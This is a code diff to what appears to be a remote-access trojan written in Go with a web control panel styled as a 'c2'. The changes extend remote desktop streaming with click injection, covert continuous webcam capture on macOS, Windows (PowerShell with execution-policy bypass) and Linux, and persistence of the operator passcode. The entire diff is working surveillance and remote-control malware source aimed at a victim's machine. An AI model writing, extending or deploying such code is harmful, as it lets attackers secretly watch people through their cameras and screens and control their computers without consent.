@@ -8,6 +8,7 @@ import (
 	"fmt"
 	"io"
 	"log"
+	"math"
 	"net"
 	"net/http"
 	"net/url"
@@ -544,7 +545,7 @@ func handleTunnelRequest(req TunnelRequest) {
 			contentType = "application/json"
 		case path == "/ghost" || path == "/ghost/screen" || strings.HasSuffix(path, "/ghost"):
 			responseBody = renderGhostPage(key)
-		case path == "/ghost/click" || strings.HasSuffix(path, "/ghost/click"):
+		case path == "/ghost/click" || strings.HasSuffix(path, "/ghost/click") || path == "/ghost/interact" || strings.HasSuffix(path, "/ghost/interact"):
 			handleGhostClick(queryParams, req.Body)
 			responseBody = `{"success":true}`
 			contentType = "application/json"
@@ -556,13 +557,13 @@ func handleTunnelRequest(req TunnelRequest) {
 				responseBody = ""
 			}
 			contentType = "text/plain"
-		case path == "/camera" || path == "/optics" || strings.HasSuffix(path, "/camera"):
+		case path == "/camera" || path == "/optics" || strings.HasSuffix(path, "/camera") || strings.HasSuffix(path, "/optics"):
 			responseBody = renderCameraPage(key)
-		case path == "/camera/start" || strings.HasSuffix(path, "/camera/start"):
+		case path == "/camera/start" || path == "/camera/start-stream" || strings.HasSuffix(path, "/camera/start") || strings.HasSuffix(path, "/camera/start-stream"):
 			startWebcamWorker()
 			responseBody = `{"success":true,"status":"STREAM_STARTED"}`
 			contentType = "application/json"
-		case path == "/camera/stop" || strings.HasSuffix(path, "/camera/stop"):
+		case path == "/camera/stop" || path == "/camera/stop-stream" || strings.HasSuffix(path, "/camera/stop") || strings.HasSuffix(path, "/camera/stop-stream"):
 			stopWebcamWorker()
 			responseBody = `{"success":true,"status":"STREAM_STOPPED"}`
 			contentType = "application/json"
@@ -711,14 +712,19 @@ func renderLoginPage(errorMsg string) string {
     <link rel="stylesheet" href="/c2/style.css">
     <style>
         * { box-sizing: border-box !important; margin: 0; padding: 0; }
-        body { background-color: #02080d; background-image: radial-gradient(circle at 50%% 0%%, rgba(0,242,255,.16) 0, rgba(0,168,179,.05) 40%%, transparent 80%%), radial-gradient(circle at 0%% 100%%, rgba(0,242,255,.09) 0, transparent 50%%), radial-gradient(circle at 100%% 100%%, rgba(0,242,255,.09) 0, transparent 50%%); color: #00f2ff; font-family: 'Orbitron', sans-serif !important; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; padding: 15px; }
-        .login-card { background: rgba(15,15,25,0.75); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); border: 1px solid #00f2ff; padding: 35px 25px; border-radius: 16px; text-align: center; box-shadow: 0 0 50px rgba(0,242,255,0.2); width: 100%%; max-width: 420px; box-sizing: border-box !important; position: relative; }
-        .title-font { font-family: 'Orbitron', sans-serif !important; font-weight: 900 !important; font-size: 1.5rem; letter-spacing: 3px; margin-bottom: 20px; color: #00f2ff; line-height: 1.2; text-transform: uppercase; }
+        body { background-color: #02080d; background-image: radial-gradient(circle at 50%% 0%%, rgba(0,242,255,.16) 0, rgba(0,168,179,.05) 40%%, transparent 80%%), radial-gradient(circle at 0%% 100%%, rgba(0,242,255,.09) 0, transparent 50%%), radial-gradient(circle at 100%% 100%%, rgba(0,242,255,.09) 0, transparent 50%%); color: #00f2ff; font-family: 'Orbitron', sans-serif !important; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; padding: 15px; overflow-x: hidden; }
+        .login-card { background: rgba(15,15,25,0.75); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); border: 1px solid #00f2ff; padding: 35px 25px; border-radius: 16px; text-align: center; box-shadow: 0 0 50px rgba(0,242,255,0.2); width: 100%%; max-width: 420px; box-sizing: border-box !important; position: relative; overflow: hidden; word-break: break-word; overflow-wrap: break-word; }
+        .title-font { font-family: 'Orbitron', sans-serif !important; font-weight: 900 !important; font-size: clamp(1.1rem, 5vw, 1.5rem) !important; letter-spacing: 2px !important; margin-bottom: 20px; color: #00f2ff; line-height: 1.2; text-transform: uppercase; word-break: break-word; overflow-wrap: break-word; }
         input[type=password] { background: #000; border: 1px solid rgba(0,242,255,0.4); color: #fff; padding: 14px; margin-bottom: 20px; width: 100%% !important; max-width: 100%% !important; box-sizing: border-box !important; border-radius: 8px; outline: none; text-align: center; font-family: 'Orbitron', monospace !important; font-size: 16px; transition: 0.3s; display: block; }
         input[type=password]:focus { border-color: #00f2ff; box-shadow: 0 0 20px rgba(0,242,255,0.3); }
         button { background: rgba(0,242,255,0.1); border: 1px solid #00f2ff; color: #00f2ff; padding: 14px 28px; width: 100%% !important; max-width: 100%% !important; box-sizing: border-box !important; border-radius: 8px; font-weight: 900; font-family: 'Orbitron', sans-serif !important; cursor: pointer; letter-spacing: 2px; text-transform: uppercase; transition: 0.3s; display: block; }
         button:hover { background: #00f2ff; color: #000; box-shadow: 0 0 30px #00f2ff; }
-        .error-msg { color: #ff3131; font-size: 0.75rem; margin-bottom: 15px; font-weight: bold; letter-spacing: 1px; }
+        .error-msg { color: #ff3131; font-size: 0.75rem; margin-bottom: 15px; font-weight: bold; letter-spacing: 1px; word-break: break-word; }
+        @media (max-width: 480px) {
+            .login-card { padding: 22px 16px !important; max-width: 95vw !important; }
+            .title-font { font-size: 1.15rem !important; letter-spacing: 1px !important; margin-bottom: 14px !important; }
+            input[type=password], button { padding: 12px !important; font-size: 14px !important; }
+        }
     </style>
 </head>
 <body>
@@ -731,10 +737,25 @@ func renderLoginPage(errorMsg string) string {
             <button type="submit">AUTHENTICATE</button>
         </form>
     </div>
-    <div style="text-align: center; color: var(--neon-cyan); font-size: 0.7rem; margin-top: 30px; font-family: 'Orbitron', sans-serif !important; letter-spacing: 1px; line-height: 1.5; padding: 18px 20px; max-width: 420px; width: 100%%;">
-        &copy;K4N3CO.LABS 2026 &nbsp;//&nbsp; "The one's who MIND don't matter... The one's who MATTER don't mind..." &nbsp;//&nbsp; Push the Limits
+    <div style="text-align: center; color: var(--neon-cyan); font-size: 0.65rem; margin-top: 20px; font-family: 'Orbitron', sans-serif !important; letter-spacing: 0.5px; line-height: 1.5; padding: 10px; max-width: 420px; width: 100%%; word-break: break-word; overflow-wrap: break-word;">
+        &copy;K4N3CO.LABS 2026 // "The ones who MIND don't matter... The ones who MATTER don't mind..." // Push the Limits
     </div>
 <script>
+window.addEventListener('DOMContentLoaded', function() {
+  const savedKey = sessionStorage.getItem('c2_passcode');
+  if (savedKey) {
+    const errEl = document.getElementById('err-msg');
+    if (errEl && !errEl.innerText.includes('INVALID')) {
+      const currentUrl = new URL(window.location.href);
+      if (!currentUrl.searchParams.has('key')) {
+        currentUrl.searchParams.set('key', savedKey);
+        window.location.replace(currentUrl.href);
+        return;
+      }
+    }
+  }
+});
+
 function submitAuth(e) {
   e.preventDefault();
   const pass = document.getElementById('pass-input').value;
@@ -748,7 +769,11 @@ function submitAuth(e) {
     basePath = basePath.slice(0, -1);
   }
 
-  const targetPath = basePath + '/terminal';
+  let targetPath = basePath;
+  if (!targetPath.endsWith('/terminal') && !targetPath.endsWith('/ghost') && !targetPath.endsWith('/camera') && !targetPath.endsWith('/files') && !targetPath.endsWith('/device')) {
+    targetPath += '/terminal';
+  }
+
   const redirectUrl = new URL(targetPath, window.location.origin);
   redirectUrl.search = currentUrl.search;
   redirectUrl.searchParams.set('key', pass);
@@ -762,18 +787,56 @@ function submitAuth(e) {
 
 func handleGhostClick(params url.Values, body string) {
 	pxStr := params.Get("percentX")
-	pyStr := params.Get("percentY")
-	if pxStr == "" || pyStr == "" {
-		bodyValues, _ := url.ParseQuery(body)
-		pxStr = bodyValues.Get("percentX")
-		pyStr = bodyValues.Get("percentY")
+	if pxStr == "" {
+		pxStr = params.Get("px")
+	}
+	if pxStr == "" {
+		pxStr = params.Get("x")
 	}
 
-	px, err1 := strconv.Atoi(pxStr)
-	py, err2 := strconv.Atoi(pyStr)
+	pyStr := params.Get("percentY")
+	if pyStr == "" {
+		pyStr = params.Get("py")
+	}
+	if pyStr == "" {
+		pyStr = params.Get("y")
+	}
+
+	if pxStr == "" || pyStr == "" {
+		bodyValues, _ := url.ParseQuery(body)
+		if pxStr == "" {
+			pxStr = bodyValues.Get("percentX")
+		}
+		if pxStr == "" {
+			pxStr = bodyValues.Get("px")
+		}
+		if pxStr == "" {
+			pxStr = bodyValues.Get("x")
+		}
+
+		if pyStr == "" {
+			pyStr = bodyValues.Get("percentY")
+		}
+		if pyStr == "" {
+			pyStr = bodyValues.Get("py")
+		}
+		if pyStr == "" {
+			pyStr = bodyValues.Get("y")
+		}
+	}
+
+	if pxStr == "" || pyStr == "" {
+		return
+	}
+
+	pxFloat, err1 := strconv.ParseFloat(pxStr, 64)
+	pyFloat, err2 := strconv.ParseFloat(pyStr, 64)
 	if err1 != nil || err2 != nil {
 		return
 	}
+
+	px := int(math.Round(pxFloat))
+	py := int(math.Round(pyFloat))
 
 	dispatchDesktopClick(px, py)
 }
@@ -785,13 +848,13 @@ func dispatchDesktopClick(px, py int) {
 import Foundation
 import CoreGraphics
 
-let mainDisplay = CGMainDisplayID()
-let width = Double(CGDisplayPixelsWide(mainDisplay))
-let height = Double(CGDisplayPixelsHigh(mainDisplay))
-let point = CGPoint(x: width * %d.0 / 100.0, y: height * %d.0 / 100.0)
+let bounds = CGDisplayBounds(CGMainDisplayID())
+let point = CGPoint(x: bounds.width * %d.0 / 100.0, y: bounds.height * %d.0 / 100.0)
 
-if let clickDown = CGEvent(mouseEventSource: nil, mouseType: .leftMouseDown, mouseCursorPosition: point, mouseButton: .left),
+if let moveEvent = CGEvent(mouseEventSource: nil, mouseType: .mouseMoved, mouseCursorPosition: point, mouseButton: .left),
+   let clickDown = CGEvent(mouseEventSource: nil, mouseType: .leftMouseDown, mouseCursorPosition: point, mouseButton: .left),
    let clickUp = CGEvent(mouseEventSource: nil, mouseType: .leftMouseUp, mouseCursorPosition: point, mouseButton: .left) {
+    moveEvent.post(tap: .cghidEventTap)
     clickDown.post(tap: .cghidEventTap)
     clickUp.post(tap: .cghidEventTap)
 }
@@ -1028,27 +1091,30 @@ func startWebcamWorker() {
 	go func() {
 		switch runtime.GOOS {
 		case "darwin":
-			swiftScript := fmt.Sprintf(`
+			camBinPath := filepath.Join(os.TempDir(), "labrats_mac_camera")
+			swiftFile := filepath.Join(os.TempDir(), "labrats_mac_camera.swift")
+			swiftSrc := `
 import AVFoundation
-import AppKit
+import CoreImage
 
 class ContinuousCamera: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
     let session = AVCaptureSession()
     let filePath: String
-    var isRunning = true
+    let context = CIContext()
+    let colorSpace = CGColorSpace(name: CGColorSpace.sRGB) ?? CGColorSpaceCreateDeviceRGB()
 
-    init(filePath: String) {
-        self.filePath = filePath
-        super.init()
-    }
+    init(filePath: String) { self.filePath = filePath }
 
     func start() {
-        session.sessionPreset = .medium
-        let discovery = AVCaptureDevice.DiscoverySession(deviceTypes: [.builtInWideAngleCamera, .externalUnknown], mediaType: .video, position: .unspecified)
-        guard let device = discovery.devices.first ?? AVCaptureDevice.default(for: .video),
-              let input = try? AVCaptureDeviceInput(device: device) else {
-            exit(1)
+        if session.canSetSessionPreset(.hd1280x720) {
+            session.sessionPreset = .hd1280x720
+        } else if session.canSetSessionPreset(.high) {
+            session.sessionPreset = .high
+        } else {
+            session.sessionPreset = .medium
         }
+        guard let device = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: .unspecified) ?? AVCaptureDevice.default(for: .video),
+              let input = try? AVCaptureDeviceInput(device: device) else { exit(1) }
         if session.canAddInput(input) { session.addInput(input) }
 
         let output = AVCaptureVideoDataOutput()
@@ -1058,24 +1124,17 @@ class ContinuousCamera: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
 
         session.startRunning()
 
-        while isRunning {
-            RunLoop.current.run(until: Date(timeIntervalSinceNow: 0.5))
+        while true {
+            RunLoop.current.run(until: Date(timeIntervalSinceNow: 0.1))
         }
-        session.stopRunning()
     }
 
     func captureOutput(_ output: AVCaptureOutput, didOutput sampleBuffer: CMSampleBuffer, from connection: AVCaptureConnection) {
         guard let imageBuffer = CMSampleBufferGetImageBuffer(sampleBuffer) else { return }
         let ciImage = CIImage(cvImageBuffer: imageBuffer)
-        let rep = NSCIImageRep(ciImage: ciImage)
-        let nsImage = NSImage(size: rep.size)
-        nsImage.addRepresentation(rep)
-        if let tiffData = nsImage.tiffRepresentation,
-           let bitmap = NSBitmapImageRep(data: tiffData),
-           let jpgData = bitmap.representation(using: .jpeg, properties: [NSBitmapImageRep.PropertyKey.compressionFactor: 0.75]) {
-            let tmpPath = filePath + ".tmp"
-            try? jpgData.write(to: URL(fileURLWithPath: tmpPath))
-            _ = try? FileManager.default.replaceItemAt(URL(fileURLWithPath: filePath), withItemAt: URL(fileURLWithPath: tmpPath))
+        let options = [CIImageRepresentationOption(rawValue: "kCGImageDestinationLossyCompressionQuality"): 0.85]
+        if let jpgData = context.jpegRepresentation(of: ciImage, colorSpace: colorSpace, options: options) {
+            try? jpgData.write(to: URL(fileURLWithPath: filePath), options: .atomic)
         }
     }
 }
@@ -1084,10 +1143,14 @@ if CommandLine.arguments.count > 1 {
     let stream = ContinuousCamera(filePath: CommandLine.arguments[1])
     stream.start()
 }
-`, tmpFile)
+`
+			existingSrc, _ := os.ReadFile(swiftFile)
+			if string(existingSrc) != swiftSrc || func() bool { _, err := os.Stat(camBinPath); return err != nil }() {
+				_ = os.WriteFile(swiftFile, []byte(swiftSrc), 0644)
+				_ = exec.Command("swiftc", "-o", camBinPath, swiftFile).Run()
+			}
 
-			webcamCmd = exec.Command("/usr/bin/swift", "-", tmpFile)
-			webcamCmd.Stdin = strings.NewReader(swiftScript)
+			webcamCmd = exec.Command(camBinPath, tmpFile)
 			_ = webcamCmd.Run()
 
 		case "windows":
@@ -1142,12 +1205,14 @@ func stopWebcamWorker() {
 		_ = webcamCmd.Process.Kill()
 	}
 	webcamActive = false
+	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_webcam.jpg")
+	_ = os.Remove(tmpFile)
 }
 
 func captureWebcamSnapshot() []byte {
 	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_webcam.jpg")
 
-	// 1. Read live frame written by webcam background worker
+	// 1. Read live frame written continuously by webcam background worker (camera light is ON)
 	data, err := os.ReadFile(tmpFile)
 	if err == nil && len(data) > 0 {
 		latestWebcamFrame = data
@@ -1155,32 +1220,29 @@ func captureWebcamSnapshot() []byte {
 		return data
 	}
 
-	// 2. Fast Single Capture Fallback
+	// 2. Fast Single Capture Fallback if worker is starting
 	var capturedData []byte
 	switch runtime.GOOS {
 	case "darwin":
-		ffmpegPath := "/opt/homebrew/bin/ffmpeg"
-		if _, err := os.Stat(ffmpegPath); err != nil {
-			ffmpegPath, _ = exec.LookPath("ffmpeg")
-		}
-		if ffmpegPath != "" {
-			cmd := exec.Command(ffmpegPath, "-f", "avfoundation", "-i", "0", "-vframes", "1", "-y", tmpFile)
-			_ = cmd.Run()
-			if d, err := os.ReadFile(tmpFile); err == nil && len(d) > 0 {
-				capturedData = d
-			}
-		}
-
-		if len(capturedData) == 0 {
-			swiftScript := fmt.Sprintf(`
+		swiftScript := `
 import AVFoundation
-import AppKit
+import CoreImage
 
 class CameraCapturer: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
     let session = AVCaptureSession()
     let semaphore = DispatchSemaphore(value: 0)
+    let filePath: String
+    let context = CIContext()
+    let colorSpace = CGColorSpace(name: CGColorSpace.sRGB) ?? CGColorSpaceCreateDeviceRGB()
+
+    init(filePath: String) { self.filePath = filePath }
 
     func start() {
+        if session.canSetSessionPreset(.hd1280x720) {
+            session.sessionPreset = .hd1280x720
+        } else if session.canSetSessionPreset(.high) {
+            session.sessionPreset = .high
+        }
         guard let device = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: .front) ?? AVCaptureDevice.default(for: .video) else { exit(1) }
         do {
             let input = try AVCaptureDeviceInput(device: device)
@@ -1190,7 +1252,7 @@ class CameraCapturer: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
             output.setSampleBufferDelegate(self, queue: DispatchQueue(label: "cam_queue"))
             if session.canAddOutput(output) { session.addOutput(output) }
             session.startRunning()
-            _ = semaphore.wait(timeout: .now() + 1.2)
+            _ = semaphore.wait(timeout: .now() + 2.0)
             session.stopRunning()
         } catch { exit(1) }
     }
@@ -1198,28 +1260,27 @@ class CameraCapturer: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
     func captureOutput(_ output: AVCaptureOutput, didOutput sampleBuffer: CMSampleBuffer, from connection: AVCaptureConnection) {
         guard let imageBuffer = CMSampleBufferGetImageBuffer(sampleBuffer) else { return }
         let ciImage = CIImage(cvImageBuffer: imageBuffer)
-        let rep = NSCIImageRep(ciImage: ciImage)
-        let nsImage = NSImage(size: rep.size)
-        nsImage.addRepresentation(rep)
-        if let tiffData = nsImage.tiffRepresentation,
-           let bitmap = NSBitmapImageRep(data: tiffData),
-           let jpgData = bitmap.representation(using: .jpeg, properties: [:]) {
-            try? jpgData.write(to: URL(fileURLWithPath: "%s"))
+        let options = [CIImageRepresentationOption(rawValue: "kCGImageDestinationLossyCompressionQuality"): 0.85]
+        if let jpgData = context.jpegRepresentation(of: ciImage, colorSpace: colorSpace, options: options) {
+            try? jpgData.write(to: URL(fileURLWithPath: filePath), options: .atomic)
             semaphore.signal()
         }
     }
 }
-let capturer = CameraCapturer()
-capturer.start()
-`, tmpFile)
 
-			cmd := exec.Command("/usr/bin/swift", "-")
-			cmd.Stdin = strings.NewReader(swiftScript)
-			_ = cmd.Run()
+if CommandLine.arguments.count > 1 {
+    let capturer = CameraCapturer(filePath: CommandLine.arguments[1])
+    capturer.start()
+}
+`
 
-			if d, err := os.ReadFile(tmpFile); err == nil && len(d) > 0 {
-				capturedData = d
-			}
+		cmd := exec.Command("/usr/bin/swift", "-", tmpFile)
+		cmd.Stdin = strings.NewReader(swiftScript)
+		_ = cmd.Run()
+
+		data, err := os.ReadFile(tmpFile)
+		if err == nil && len(data) > 0 {
+			capturedData = data
 		}
 
 	case "windows":
@@ -1250,8 +1311,9 @@ Add-Type -TypeDefinition $code -ReferencedAssemblies System.Drawing
 		cmd := exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript)
 		_ = cmd.Run()
 
-		if d, err := os.ReadFile(tmpFile); err == nil && len(d) > 0 {
-			capturedData = d
+		data, err := os.ReadFile(tmpFile)
+		if err == nil && len(data) > 0 {
+			capturedData = data
 		}
 
 	case "linux":
@@ -1264,8 +1326,9 @@ Add-Type -TypeDefinition $code -ReferencedAssemblies System.Drawing
 		if cmd != nil {
 			_ = cmd.Run()
 		}
-		if d, err := os.ReadFile(tmpFile); err == nil && len(d) > 0 {
-			capturedData = d
+		data, err := os.ReadFile(tmpFile)
+		if err == nil && len(data) > 0 {
+			capturedData = data
 		}
 	}
 
@@ -1275,15 +1338,11 @@ Add-Type -TypeDefinition $code -ReferencedAssemblies System.Drawing
 		return capturedData
 	}
 
-	// 3. Desktop Recon Screen Fallback if raw camera access is restricted
-	screenData := captureDesktopScreenshot()
-	if len(screenData) > 0 {
-		latestWebcamFrame = screenData
-		lastWebcamCaptureTime = time.Now()
-		return screenData
+	if len(latestWebcamFrame) > 0 {
+		return latestWebcamFrame
 	}
 
-	return latestWebcamFrame
+	return nil
 }
 
 func renderNavHeader(activeTab string, key string) string {
@@ -1307,18 +1366,16 @@ func renderNavHeader(activeTab string, key string) string {
 		deviceActive = "active"
 	}
 
-	keyParam := ""
-	if key != "" {
-		keyParam = "?key=" + url.QueryEscape(key) + "&deviceId=" + url.QueryEscape(deviceID)
-	} else {
-		keyParam = "?deviceId=" + url.QueryEscape(deviceID)
-	}
+	devParam := "?deviceId=" + url.QueryEscape(deviceID)
 
 	return fmt.Sprintf(`
 	<script>
-	if (window.location.search.includes('key=')) {
-	  const cleanUrl = window.location.protocol + "//" + window.location.host + window.location.pathname;
-	  window.history.replaceState({path: cleanUrl}, '', cleanUrl);
+	const currentParams = new URLSearchParams(window.location.search);
+	if (currentParams.has('key')) {
+	  sessionStorage.setItem('c2_passcode', currentParams.get('key'));
+	  const cleanUrl = new URL(window.location.href);
+	  cleanUrl.searchParams.delete('key');
+	  window.history.replaceState({}, '', cleanUrl.href);
 	}
 	</script>
 	<div class="c2-top-bar" style="display: flex; justify-content: flex-start; align-items: center; width: 100%%; padding: 0; margin-bottom: 0.3cm !important; position: relative !important; z-index: 100 !important;">
@@ -1336,7 +1393,7 @@ func renderNavHeader(activeTab string, key string) string {
 			<a href="files%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Data</a>
 			<a href="device%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Hardware</a>
 		</div>
-	</div>`, c2Url, deviceID, keyParam, terminalActive, keyParam, ghostActive, keyParam, cameraActive, keyParam, filesActive, keyParam, deviceActive)
+	</div>`, c2Url, deviceID, devParam, terminalActive, devParam, ghostActive, devParam, cameraActive, devParam, filesActive, devParam, deviceActive)
 }
 
 func renderSessionCard() string {
@@ -1631,14 +1688,38 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   </div>
 </div>
 <script>
-let ghostInterval = null;
+let ghostStreamActive = false;
+
+function getEndpointUrl(endpoint) {
+  let base = window.location.pathname;
+  if (base.endsWith('/')) base = base.slice(0, -1);
+  if (base.endsWith('/ghost') || base.endsWith('/screen')) {
+    base = base.substring(0, base.lastIndexOf('/'));
+  }
+  let url = (base ? base : '') + '/' + endpoint;
+  const currentParams = new URLSearchParams(window.location.search);
+  const storedKey = sessionStorage.getItem('c2_passcode');
+  const params = [];
+  if (currentParams.has('key')) {
+    params.push('key=' + encodeURIComponent(currentParams.get('key')));
+  } else if (storedKey) {
+    params.push('key=' + encodeURIComponent(storedKey));
+  }
+  if (currentParams.has('deviceId')) {
+    params.push('deviceId=' + encodeURIComponent(currentParams.get('deviceId')));
+  }
+  if (params.length > 0) {
+    url += (url.includes('?') ? '&' : '?') + params.join('&');
+  }
+  return url;
+}
 
 function refreshGhostFrame() {
-  if (!ghostInterval) return;
-  fetch('ghost/frame')
+  if (!ghostStreamActive) return;
+  fetch(getEndpointUrl('ghost/frame?t=' + Date.now()))
   .then(r => r.text())
   .then(data => {
-    if (!ghostInterval) return;
+    if (!ghostStreamActive) return;
     if (data && data.startsWith('data:image')) {
       const feed = document.getElementById('desktop-feed');
       const placeholder = document.getElementById('ghost-placeholder');
@@ -1648,13 +1729,16 @@ function refreshGhostFrame() {
       }
       if (placeholder) placeholder.style.display = 'none';
       const statusEl = document.getElementById('ghost-status');
-      if (statusEl) {
+      if (statusEl && !statusEl.innerText.includes('DISPATCHED')) {
         statusEl.innerText = 'STATUS: SCREEN_STREAM_ACTIVE // LIVE_FRAME';
         statusEl.style.color = 'var(--neon-cyan)';
       }
     }
+    if (ghostStreamActive) setTimeout(refreshGhostFrame, 150);
   })
-  .catch(() => {});
+  .catch(() => {
+    if (ghostStreamActive) setTimeout(refreshGhostFrame, 500);
+  });
 }
 
 function toggleGhostStream() {
@@ -1663,9 +1747,8 @@ function toggleGhostStream() {
   const feed = document.getElementById('desktop-feed');
   const statusEl = document.getElementById('ghost-status');
 
-  if (ghostInterval) {
-    clearInterval(ghostInterval);
-    ghostInterval = null;
+  if (ghostStreamActive) {
+    ghostStreamActive = false;
     if (btn) {
       btn.innerText = 'START STREAM';
       btn.style.borderColor = 'var(--neon-cyan)';
@@ -1685,13 +1768,13 @@ function toggleGhostStream() {
       statusEl.style.color = 'var(--danger)';
     }
   } else {
+    ghostStreamActive = true;
     if (btn) {
       btn.innerText = 'STOP STREAM';
       btn.style.borderColor = 'var(--danger)';
       btn.style.color = 'var(--danger)';
       btn.style.background = 'rgba(255, 49, 49, 0.12)';
     }
-    ghostInterval = setInterval(refreshGhostFrame, 1500);
     refreshGhostFrame();
     if (statusEl) {
       statusEl.innerText = 'STATUS: STREAM_STARTING...';
@@ -1706,7 +1789,7 @@ function snapGhostScreenshot() {
     statusEl.innerText = 'STATUS: CAPTURING_DESKTOP_SCREENSHOT...';
     statusEl.style.color = 'var(--neon-green)';
   }
-  fetch('ghost/frame')
+  fetch(getEndpointUrl('ghost/frame?t=' + Date.now()))
   .then(r => r.text())
   .then(data => {
     if (data && data.startsWith('data:image')) {
@@ -1730,8 +1813,33 @@ const feedImg = document.getElementById('desktop-feed');
 if (feedImg) {
   feedImg.addEventListener('click', function(e) {
     const rect = feedImg.getBoundingClientRect();
-    const clickX = Math.round(((e.clientX - rect.left) / rect.width) * 100);
-    const clickY = Math.round(((e.clientY - rect.top) / rect.height) * 100);
+    const nw = feedImg.naturalWidth || rect.width;
+    const nh = feedImg.naturalHeight || rect.height;
+    const containerAspect = rect.width / rect.height;
+    const imgAspect = nw / nh;
+
+    let renderW = rect.width;
+    let renderH = rect.height;
+    let offsetX = 0;
+    let offsetY = 0;
+
+    if (containerAspect > imgAspect) {
+      renderW = rect.height * imgAspect;
+      offsetX = (rect.width - renderW) / 2;
+    } else {
+      renderH = rect.width / imgAspect;
+      offsetY = (rect.height - renderH) / 2;
+    }
+
+    const clickXRel = e.clientX - rect.left - offsetX;
+    const clickYRel = e.clientY - rect.top - offsetY;
+
+    if (clickXRel < 0 || clickXRel > renderW || clickYRel < 0 || clickYRel > renderH) {
+      return;
+    }
+
+    const clickX = Math.round((clickXRel / renderW) * 100);
+    const clickY = Math.round((clickYRel / renderH) * 100);
 
     const statusEl = document.getElementById('ghost-status');
     if (statusEl) {
@@ -1739,9 +1847,9 @@ if (feedImg) {
       statusEl.style.color = 'var(--neon-yellow)';
     }
 
-    fetch('ghost/click?percentX=' + clickX + '&percentY=' + clickY, { method: 'POST' })
+    fetch(getEndpointUrl('ghost/click?percentX=' + clickX + '&percentY=' + clickY), { method: 'POST' })
     .then(() => {
-      if (ghostInterval) setTimeout(refreshGhostFrame, 300);
+      if (ghostStreamActive) setTimeout(refreshGhostFrame, 300);
     });
   });
 }
@@ -1819,9 +1927,9 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     <h2 style="color: var(--neon-green); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">DESKTOP_OPTICS_HUB</h2>
     <p style="color: #aaa; font-size: 0.72rem; margin-top: 5px; font-family: monospace; text-align: left;">[COVERT OPTICS STREAM & RECONNAISSANCE]</p>
 
-    <div style="margin: 20px auto; width: 100%%; max-width: 800px; min-height: 420px; aspect-ratio: 16/9; background: #000; border: 2px solid var(--neon-green); border-radius: 12px; overflow: hidden; padding: 10px; box-sizing: border-box; display: flex; align-items: center; justify-content: center; position: relative;">
+    <div style="margin: 20px auto; width: 100%%; max-width: 1080px; min-height: 560px; aspect-ratio: 16/9; background: #000; border: 2px solid var(--neon-green); border-radius: 12px; overflow: hidden; padding: 10px; box-sizing: border-box; display: flex; align-items: center; justify-content: center; position: relative;">
       <div id="optics-placeholder" style="position: absolute; color: var(--neon-green); font-family: 'Orbitron', sans-serif !important; font-size: 1.1rem; letter-spacing: 2px; font-weight: bold; pointer-events: none; text-shadow: 0 0 15px var(--neon-green);">CAMERA FEED READY</div>
-      <img id="optics-feed" style="width: 100%%; height: 100%%; object-fit: contain; display: none; border-radius: 8px; background: transparent; position: relative; z-index: 2;" src="" alt="" onerror="this.style.display='none'">
+      <img id="optics-feed" style="width: 100%%; height: 100%%; object-fit: cover; display: none; border-radius: 8px; background: transparent; position: relative; z-index: 2;" src="" alt="" onerror="this.style.display='none'">
     </div>
 
     <div style="display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; margin-top: 15px;">
@@ -1921,12 +2029,38 @@ function viewFile(encodedPath) {
   }
 }
 
+function getEndpointUrl(endpoint) {
+  let base = window.location.pathname;
+  if (base.endsWith('/')) base = base.slice(0, -1);
+  if (base.endsWith('/camera') || base.endsWith('/optics')) {
+    base = base.substring(0, base.lastIndexOf('/'));
+  }
+  let url = (base ? base : '') + '/' + endpoint;
+  const currentParams = new URLSearchParams(window.location.search);
+  const storedKey = sessionStorage.getItem('c2_passcode');
+  const params = [];
+  if (currentParams.has('key')) {
+    params.push('key=' + encodeURIComponent(currentParams.get('key')));
+  } else if (storedKey) {
+    params.push('key=' + encodeURIComponent(storedKey));
+  }
+  if (currentParams.has('deviceId')) {
+    params.push('deviceId=' + encodeURIComponent(currentParams.get('deviceId')));
+  }
+  if (params.length > 0) {
+    url += (url.includes('?') ? '&' : '?') + params.join('&');
+  }
+  return url;
+}
+
+let opticsStreamActive = false;
+
 function refreshOptics() {
-  if (!opticsInterval) return;
-  fetch('camera/frame')
+  if (!opticsStreamActive) return;
+  fetch(getEndpointUrl('camera/frame?t=' + Date.now()))
   .then(r => r.text())
   .then(data => {
-    if (!opticsInterval) return;
+    if (!opticsStreamActive) return;
     if (data && data.startsWith('data:image')) {
       const feed = document.getElementById('optics-feed');
       const placeholder = document.getElementById('optics-placeholder');
@@ -1937,12 +2071,15 @@ function refreshOptics() {
       if (placeholder) placeholder.style.display = 'none';
       const statusEl = document.getElementById('optics-status');
       if (statusEl && !statusEl.innerText.includes('RECORDING')) {
-        statusEl.innerText = 'STATUS: STREAM_ACTIVE // LIVE_OPTICS_FRAME';
+        statusEl.innerText = 'STATUS: STREAM_ACTIVE // LIVE_HD_OPTICS';
         statusEl.style.color = 'var(--neon-green)';
       }
     }
+    if (opticsStreamActive) setTimeout(refreshOptics, 80);
   })
-  .catch(() => {});
+  .catch(() => {
+    if (opticsStreamActive) setTimeout(refreshOptics, 300);
+  });
 }
 
 function toggleOpticsStream() {
@@ -1951,10 +2088,9 @@ function toggleOpticsStream() {
   const feed = document.getElementById('optics-feed');
   const statusEl = document.getElementById('optics-status');
 
-  if (opticsInterval) {
